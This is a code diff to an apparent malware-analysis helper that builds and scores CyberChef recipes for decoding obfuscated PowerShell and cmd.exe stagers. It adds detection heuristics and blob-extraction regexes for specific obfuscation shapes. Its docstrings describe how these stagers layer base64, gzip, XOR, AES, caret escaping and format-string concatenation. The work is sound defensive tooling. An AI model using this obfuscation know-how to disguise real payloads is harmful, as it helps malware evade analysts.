+def detect_cmd_dosfuscation(user_input: str, recipe: list) -> None:
+    """
+    Heuristic: input is cmd.exe DOSfuscation (Bohannon-style escape + SET +
+    delayed-expansion obfuscation), which is fundamentally out of scope for
+    SousChef + CyberChef. Deobfuscating this requires cmd.exe parser semantics
+    (executing SET assignments, resolving `!var:~s,l!` delayed expansion, FOR-
+    loop iteration) that CyberChef has no operations for.
+
+    Producing a base64/gzip/XOR recipe for this input is always wrong — the
+    analyst will waste time on the wrong decode chain. The right output is a
+    single Comment op explaining the limitation and pointing at dedicated
+    tools (Mandiant cmd-deobfuscator, Invoke-DOSfuscation reverser, sandbox).
+
+    Fires when:
+    - input begins with cmd.exe / cmd /c / CMd.exe
+    - `^` density is high (>= 15% of total characters — cmd's escape char)
+    - recipe is NOT a single Comment-only response
+    """
+    import re as _re
+
+    starts_with_cmd = bool(_re.match(r"\s*(?:cmd\.exe|cmd\s+/[a-z]|cmd\s*/v)", user_input, _re.IGNORECASE))
+    if not starts_with_cmd:
+        return
+
+    caret_density = user_input.count("^") / max(len(user_input), 1)
+    if caret_density < 0.15:
+        return  # has cmd.exe header but not heavily obfuscated — let normal flow handle
+
+    is_comment_only = len(recipe) == 1 and recipe[0].get("op") == "Comment"
+    if is_comment_only:
+        _signal("dosfuscation_acknowledged", 0,
+                "Input is cmd.exe DOSfuscation (out of scope for CyberChef) — "
+                "model correctly returned a Comment op explaining the limitation.")
+        return
+
+    _signal("dosfuscation_misread", -50,
+            f"Input is cmd.exe DOSfuscation ({user_input.count('^')} `^` escape chars, "
+            f"{caret_density:.0%} of input). CyberChef has no ops for cmd.exe runtime "
+            "semantics (SET expansion, `!var:~s,l!` delayed expansion, FOR-loop "
+            "iteration), so the recipe will not produce useful output regardless of "
+            "shape.",
+            action="Don't run this recipe. Use a dedicated cmd.exe deobfuscator: "
+                   "Mandiant cmd-deobfuscator (github.com/mandiant/flare-cmd-deobfuscator), "
+                   "Invoke-DOSfuscation's reverser, or detonate in a cmd.exe sandbox.")
+
+
+def detect_spurious_utf16_decode(user_input: str, recipe: list) -> None:
+    """
+    Heuristic: `Decode text UTF-16LE` was appended after `Raw Inflate` / `Gunzip`
+    even though the source explicitly specifies an ASCII (or UTF-8) StreamReader
+    encoding. The decompressed bytes ARE the text in that case — re-interpreting
+    them as UTF-16 produces the classic CJK-glyph garbage output.
+
+    Fires when:
+    - input contains `DeflateStream` or `GzipStream` (the inflate/gunzip context)
+    - input contains `[Text.Encoding]::ASCII` or `[Text.Encoding]::UTF8` (or no
+      Unicode hints at all in a StreamReader call)
+    - input does NOT contain `Unicode.GetString` or `[Text.Encoding]::Unicode`
+      (which WOULD justify UTF-16LE decoding)
+    - recipe contains `Decode text` after a `Raw Inflate` or `Gunzip` op
+    """
+    import re as _re
+
+    has_deflate_or_gzip = bool(_re.search(r"DeflateStream|GzipStream", user_input))
+    if not has_deflate_or_gzip:
+        return
+
+    has_unicode_hint = bool(_re.search(
+        r"Unicode\.GetString|\[Text\.Encoding\]::Unicode|\[System\.Text\.Encoding\]::Unicode",
+        user_input
+    ))
+    if has_unicode_hint:
+        return  # UTF-16LE Decode text would be warranted here
+
+    has_ascii_or_utf8 = bool(_re.search(
+        r"\[(?:System\.)?Text\.Encoding\]::(?:ASCII|UTF8)",
+        user_input
+    ))
+    if not has_ascii_or_utf8:
+        return  # ambiguous — don't fire
+
+    ops = [s.get("op", "") for s in recipe]
+    decompress_idx = next((i for i, o in enumerate(ops) if o in ("Raw Inflate", "Gunzip")), None)
+    if decompress_idx is None:
+        return
+    if "Decode text" in ops[decompress_idx + 1:]:
+        decode_idx = next((i for i, o in enumerate(ops) if o == "Decode text"), None)
+        decode_pos = f"op {decode_idx + 1}" if decode_idx is not None else "the trailing Decode text op"
+        _signal("spurious_utf16_decode", -20,
+                "Source specifies `[Text.Encoding]::ASCII` (or UTF-8) for the StreamReader, "
+                "but recipe appends `Decode text UTF-16LE` after decompression — that op will "
+                "re-interpret the ASCII bytes as UTF-16 and produce CJK-glyph garbage.",
+                action=f"Disable {decode_pos} (Decode text) — click the prohibition icon next to it.")
+
+
+def detect_format_string_obfuscation(user_input: str, recipe: list) -> None:
+    """
+    Heuristic: detect PowerShell `-f` format-string + `''+''` concatenation
+    obfuscation in the raw input. This is the `powershell.exe -c '...'` stager
+    shape (NOT `-EncodedCommand`) where the base64 blob is split across many
+    `''+''` joins with `{0}`/`{1}` placeholders that get filled in at runtime
+    by a trailing `-f''X'',''Y'',...` operator.
+
+    The model frequently misreads this as a UTF-16LE base64 outer wrapper and
+    starts the recipe with `From Base64 + Decode text` — silently destroying
+    the input. The correct outer chain is several Find / Replace ops to strip
+    `''+''` and substitute the `{N}` placeholders, then Regular expression to
+    extract the assembled blob.
+
+    Fires when the input has the format-string signature AND the recipe lacks
+    enough Find / Replace ops to perform the cleanup (need at least 2: one
+    for `''+''` collapse, one for placeholder substitution). Also fires when
+    the recipe begins with the wrong wrapper shape.
+    """
+    import re as _re
+
+    concat_count = len(_re.findall(r"''\s*\+\s*''", user_input))
+    has_placeholder = bool(_re.search(r"\{[0-9]\}", user_input))
+    has_f_operator  = bool(_re.search(r"\)\s*-f\s*'", user_input))
+
+    if not (concat_count >= 3 and has_placeholder and has_f_operator):
+        return
+
+    ops = [s.get("op", "") for s in recipe]
+    fr_count = sum(1 for o in ops if o == "Find / Replace")
+    starts_with_b64_utf16 = (
+        len(ops) >= 2 and ops[0] == "From Base64" and ops[1] == "Decode text"
+    )
+
+    if starts_with_b64_utf16:
+        _signal("format_string_obfuscation_misread", -30,
+                "Input has PowerShell -f format-string + ''+'' concatenation obfuscation "
+                f"({concat_count} ''+'' joins, {{N}} placeholders, trailing -f operator) "
+                "but recipe starts with 'From Base64 + Decode text' — that is the "
+                "-EncodedCommand wrapper shape, NOT the -c '...' wrapper. The visible input "
+                "is plaintext PowerShell; the blob is hidden inside the format-string assembly. "
+                "Outer chain should be: Find / Replace ''[+]'' → Find / Replace {0}/{1}/... → "
+                "Regular expression → From Base64 → Gunzip.")
+        return
+
+    if fr_count < 2:
+        _signal("missing_format_string_cleanup", -25,
+                "Input has PowerShell -f format-string + ''+'' concatenation obfuscation "
+                f"({concat_count} ''+'' joins, {{N}} placeholders, trailing -f operator) "
+                f"but recipe has only {fr_count} Find / Replace op(s). Need at least one "
+                "to collapse `''+''` and one per `{N}` placeholder substitution before any "
+                "base64 extraction will produce a clean blob.")
+        return
+
+    # Over-substitution: model flattened multiple independent -f operators into
+    # one global substitution table. Each -f is scoped to its own parenthesized
+    # expression; only the one attached to the long base64 chunk matters. The
+    # extras are harmless to the base64 (no effect on the regex extraction) but
+    # bloat the recipe and the CyberChef URL.
+    if fr_count >= 8:
+        _signal("over_substitution", -10,
+                f"Recipe has {fr_count} Find / Replace ops for format-string cleanup — likely "
+                "over-substituting. Each `-f` operator in PowerShell is scoped to its own "
+                "parenthesized expression; only the `-f` attached to the long base64 chunk "
+                "matters (typically just `{0}` and `{1}`). The extras are no-ops on the base64 "
+                "but bloat the recipe and the CyberChef URL.",
+                action="Disable the Find / Replace ops for `{2}` through `{N}` — only `''+''`, `{0}`, and `{1}` are needed for the long base64 chunk. Output won't change; URL will be much shorter.")
 
 
 def extract_blob(user_input: str, recipe: list) -> str:
@@ -785,7 +1212,7 @@ def extract_blob(user_input: str, recipe: list) -> str:
 
     if first_op == "From Base64" or (len(recipe) > 1 and recipe[0].get("op") == "Regular expression" and recipe[1].get("op") == "Reverse"):
         # Invoke-Obfuscation COMPRESS: reversed base64 inside FromBase64String('[[-1..-N]])
-        m = re.search(r"FromBase64String\(['\"]([A-Za-z0-9+/=]+)['\"]\s*\[\[-1\.\.-\d+\]\]\)", user_input)
+        m = re.search(r"FromBase64String\(\\?['\"]([A-Za-z0-9+/=]+)\\?['\"]\s*\[\[-1\.\.-\d+\]\]\)", user_input)
         if m:
             blob = m.group(1).strip()
             _signal("blob_isolated", 0, f"Extracted reversed base64 blob from COMPRESS pattern ({len(blob)} chars)")
@@ -794,6 +1221,21 @@ def extract_blob(user_input: str, recipe: list) -> str:
     # Find / Replace pattern — extract just the obfuscated blob variable
     if first_op == "Find / Replace":
         import re as _re_fr
+
+        # Format-string + concat case: blob is split across many `''+''` joins
+        # with `{N}` placeholders, reassembled at runtime by a trailing `-f`
+        # operator. The recipe's own Find / Replace + Regex chain handles
+        # extraction — passing the full input is intentional, not a fallback.
+        # Same signature as detect_format_string_obfuscation.
+        if (len(_re_fr.findall(r"''\s*\+\s*''", user_input)) >= 3
+                and _re_fr.search(r"\{[0-9]\}", user_input)
+                and _re_fr.search(r"\)\s*-f\s*'", user_input)):
+            _signal("blob_intentional_full", 0,
+                    "Recipe begins with Find / Replace cleanup of format-string "
+                    "concatenation — passing full input is intentional (the recipe "
+                    "performs extraction itself via the trailing Regular expression op)")
+            return user_input.strip()
+
         # Look for $s = '...' or $encoded = '...' etc.
         m = _re_fr.search(r"""\$\w+\s*=\s*['"]([A-Za-z0-9+/=@!#%^&*_~|<>?,;: -]+)['"]""", user_input)
         if m:
@@ -804,13 +1246,13 @@ def extract_blob(user_input: str, recipe: list) -> str:
     # AES check must come before generic From Base64 — $key/$iv would be matched first otherwise
     if any(s.get("op") == "AES Decrypt" for s in recipe):
         # Try to find $enc assignment specifically — that's the ciphertext, not $key or $iv
-        m = re.search(r"\$enc\s*=\s*\[.*?FromBase64String\(['\"]([A-Za-z0-9+/=]+)['\"]\)", user_input, re.IGNORECASE)
+        m = re.search(r"\$enc\s*=\s*\[.*?FromBase64String\(\\?['\"]([A-Za-z0-9+/=]+)\\?['\"]\)", user_input, re.IGNORECASE)
         if m:
             blob = m.group(1).strip()
             _signal("blob_isolated", 0, f"Extracted AES ciphertext blob from $enc ({len(blob)} chars)")
             return blob
         # Fallback: longest base64 blob is most likely the ciphertext
-        blobs = re.findall(r"FromBase64String\(['\"]([A-Za-z0-9+/=]+)['\"]\)", user_input)
+        blobs = re.findall(r"FromBase64String\(\\?['\"]([A-Za-z0-9+/=]+)\\?['\"]\)", user_input)
         if blobs:
             blob = max(blobs, key=len)
             _signal("blob_isolated_fallback", -3, f"Used longest base64 blob as AES ciphertext ({len(blob)} chars) — couldn't isolate $enc specifically")
@@ -826,18 +1268,22 @@ def extract_blob(user_input: str, recipe: list) -> str:
             _signal("blob_isolated", 0, f"Extracted hex-with-separators blob from variable ({len(blob)} chars)")
             return blob
 
-    if first_op == "From Base64":
-        # Variable assignment pattern: $enc = 'blob' where blob is later passed to FromBase64String
-        # This handles double-base64 and similar patterns where the blob is stored in a variable
+    if first_op == "From Base64" or first_op == "URL Decode":
+        # Variable assignment pattern: $enc = 'blob' where blob is later passed to FromBase64String.
+        # Char class includes % to handle URL-encoded base64 (%3D for =, %2F for /, %2B for +)
+        # — common in HTTP-captured payloads where the blob was URL-encoded in transit.
         import re as _re_var
-        m = _re_var.search(r"""\$\w+\s*=\s*'([A-Za-z0-9+/=]+)'""", user_input)
+        m = _re_var.search(r"""\$\w+\s*=\s*'([A-Za-z0-9+/=%]+)'""", user_input)
         if m and len(m.group(1)) > 20:
             blob = m.group(1).strip()
             _signal("blob_isolated", 0, f"Extracted base64 blob from variable assignment ({len(blob)} chars)")
             return blob
 
         # PowerShell: ::FromBase64String("...") or ::FromBase64String('...')
-        m = re.search(r'FromBase64String\(["\']([A-Za-z0-9+/=\s]+)["\']\)', user_input)
+        # `\\?` allows escaped quotes (`\"BLOB\"`) — common when the analyst pastes
+        # a `cmd /c "powershell -c ..."`-style command line where the inner
+        # double-quotes were escaped for the outer command interpreter.
+        m = re.search(r'FromBase64String\(\\?["\']([A-Za-z0-9+/=\s]+)\\?["\']\)', user_input)
         if m:
             blob = m.group(1).strip()
             _signal("blob_isolated", 0, f"Extracted base64 blob from FromBase64String() ({len(blob)} chars)")
@@ -871,6 +1317,15 @@ def extract_blob(user_input: str, recipe: list) -> str:
             blob = m.group(0).strip()
             _signal("blob_isolated", 0, f"Extracted URL-encoded blob ({len(blob)} chars)")
             return blob
+
+    # Recipe leads with Regular expression (and isn't the COMPRESS pattern handled
+    # at the top of this function). The regex is consuming the full script — that's
+    # intentional, not a fallback. Used for plaintext string-concat extraction,
+    # bracketed [char] patterns, etc.
+    if first_op == "Regular expression":
+        _signal("blob_intentional_full", 0,
+                "Recipe leads with Regular expression — passing full script as input (intentional)")
+        return user_input.strip()
 
     # Fallback — return full input, CyberChef will process it with remove_non_alphabet_chars
     _signal("blob_fallback", -25, "Could not isolate blob — passing full input to CyberChef")
@@ -1060,8 +1515,19 @@ def print_static_validation(issues: list) -> None:
 # ops like Reverse, Regular expression, Find / Replace stripped out). Either an exact
 # core match or an ends-with match counts.
 _KNOWN_PATTERNS = [
+    # 5-op: PowerShell -EncodedCommand wrapping inner chains
     (("From Base64", "Decode text", "Regular expression", "From Base64", "XOR"), "PowerShell -EncodedCommand wrapping base64+XOR"),
     (("From Base64", "Decode text", "Regular expression", "From Base64", "Gunzip"), "PowerShell -EncodedCommand wrapping base64+gzip"),
+
+    # 3-op: classic multi-layer droppers (most common DFIR chains)
+    (("From Base64", "Gunzip", "XOR"),       "base64 + gzip + XOR"),
+    (("From Base64", "XOR", "Gunzip"),       "base64 + XOR + gzip"),
+    (("From Base64", "Raw Inflate", "XOR"),  "base64 + raw deflate + XOR"),
+    (("From Base64", "AES Decrypt", "Gunzip"),"base64 + AES + gzip"),
+    (("From Base64", "RC4", "Gunzip"),       "base64 + RC4 + gzip"),
+    (("From Hex", "XOR", "Gunzip"),          "hex + XOR + gzip"),
+
+    # 2-op: standard chains
     (("From Base64", "Decode text"),     "PowerShell -EncodedCommand (UTF-16LE)"),
     (("From Base64", "Gunzip"),          "base64 + gzip"),
     (("From Base64", "Raw Inflate"),     "base64 + raw deflate"),
@@ -1100,10 +1566,13 @@ def compute_confidence(recipe: list, unknown_ops: list, static_issues=None) -> d
     """
     score = 100
     items: list = []
+    actions: list = []
 
     for sig in _SIGNALS:
         score += sig["impact"]
         items.append(("good" if sig["impact"] >= 0 else "bad", sig["msg"]))
+        if sig.get("action"):
+            actions.append(sig["action"])
 
     if unknown_ops:
         score -= 20 * len(unknown_ops)
@@ -1141,7 +1610,7 @@ def compute_confidence(recipe: list, unknown_ops: list, static_issues=None) -> d
     elif score >= 50: tier = "MEDIUM"
     else:             tier = "LOW"
 
-    return {"tier": tier, "score": score, "items": items}
+    return {"tier": tier, "score": score, "items": items, "actions": actions}
 
 
 def print_confidence(report: dict) -> None:
@@ -1152,6 +1621,42 @@ def print_confidence(report: dict) -> None:
     for kind, msg in report["items"]:
         mark = _ok("✓") if kind == "good" else _fail("✗")
         print(f"  {mark} {msg}")
+    print()
+
+
+def is_comment_only_recipe(recipe: list) -> bool:
+    """A recipe is "Comment-only" when SousChef has detected the input is out of
+    scope and produced a single Comment op as the deliverable (e.g. cmd.exe
+    DOSfuscation). The Comment text IS the output — there's no encoded blob
+    to bake, so generating a CyberChef URL just adds friction (analyst has to
+    click through to read text the terminal could show directly)."""
+    return len(recipe) == 1 and recipe[0].get("op") == "Comment"
+
+
+def print_comment_notice(recipe: list) -> None:
+    """Render a Comment-only recipe's text as the primary terminal output,
+    in lieu of a CyberChef URL. Wraps to terminal width."""
+    import shutil, textwrap
+    args = recipe[0].get("args", [])
+    text = args[0] if args and isinstance(args[0], str) else "(empty Comment)"
+    width = max(60, min(100, shutil.get_terminal_size((80, 20)).columns - 4))
+    print(f"\n{_bold(_warn('Notice from SousChef:'))}")
+    for line in textwrap.wrap(text, width=width, break_long_words=False,
+                              break_on_hyphens=False, replace_whitespace=False):
+        print(f"  {line}")
+    print()
+    print(_dim("  (No CyberChef URL generated — SousChef cannot produce a useful recipe for this input.)"))
+
+
+def print_next_steps(report: dict) -> None:
+    """Render the actionable subset of confidence signals as imperatives.
+    Called after the URL block so the action items are the last thing on screen."""
+    actions = report.get("actions") or []
+    if not actions:
+        return
+    print(f"\n{_bold(_warn('Next steps in CyberChef:'))}")
+    for a in actions:
+        print(f"  {_warn('→')} {a}")
     print()
 
 
@@ -1271,7 +1776,13 @@ def main():
 
     recipe = sanitize_recipe(recipe)
     recipe = normalize_recipe_args(recipe)
-    detect_redundant_pairs(recipe)  # always-on, records signals for confidence
+    detect_redundant_pairs(recipe)             # always-on, records signals for confidence
+    detect_potential_short_stop(recipe)        # heuristic: stopped at Decode text after wrapper
+    detect_missing_xor(user_input, recipe)     # heuristic: previews outer wrapper, flags missing XOR
+    detect_missing_rot13(user_input, recipe)   # heuristic: previews outer wrapper, flags missing ROT13
+    detect_format_string_obfuscation(user_input, recipe)  # heuristic: -c '...' with -f format-string + ''+'' concat
+    detect_spurious_utf16_decode(user_input, recipe)      # heuristic: Decode text UTF-16LE after deflate/gunzip when source is ASCII
+    detect_cmd_dosfuscation(user_input, recipe)           # heuristic: Bohannon-style cmd.exe DOSfuscation (out of scope)
 
     _, unknown_ops = validate_recipe(recipe)
 
@@ -1283,10 +1794,13 @@ def main():
         print_static_validation(static_issues)
 
     # extract_blob records blob_isolated / blob_fallback signals — must run before
-    # compute_confidence reads _SIGNALS.
-    blob = extract_blob(user_input, recipe) if not args.no_url else None
+    # compute_confidence reads _SIGNALS. Skip for Comment-only recipes (no blob
+    # to extract — the recipe is a notice to the analyst, not a decode chain).
+    comment_only = is_comment_only_recipe(recipe)
+    blob = extract_blob(user_input, recipe) if (not args.no_url and not comment_only) else None
 
-    print_confidence(compute_confidence(recipe, unknown_ops, static_issues))
+    confidence_report = compute_confidence(recipe, unknown_ops, static_issues)
+    print_confidence(confidence_report)
 
     # Save / print raw JSON before the URL so the URL stays the last thing on screen.
     if args.save_json:
@@ -1301,7 +1815,12 @@ def main():
         print(f"\n{_bold('Raw Recipe JSON')}")
         print(json.dumps(recipe, indent=2))
 
-    if not args.no_url:
+    if comment_only:
+        # Out-of-scope handoff: the Comment text is the deliverable. Surface it
+        # directly in the terminal instead of routing the analyst through a
+        # CyberChef tab to read it.
+        print_comment_notice(recipe)
+    elif not args.no_url:
         url = build_cyberchef_url(recipe, blob)
 
         copied = (not args.no_copy) and copy_to_clipboard(url)
@@ -1322,6 +1841,10 @@ def main():
         if notes:
             print(_dim("  → ") + _dim(", ").join(notes))
         print()
+
+    # Print actionable next steps last so they're the bottom-most thing on screen
+    # — analyst tabs back from the browser and the action is right there.
+    print_next_steps(confidence_report)
 
 
 if __name__ == "__main__":
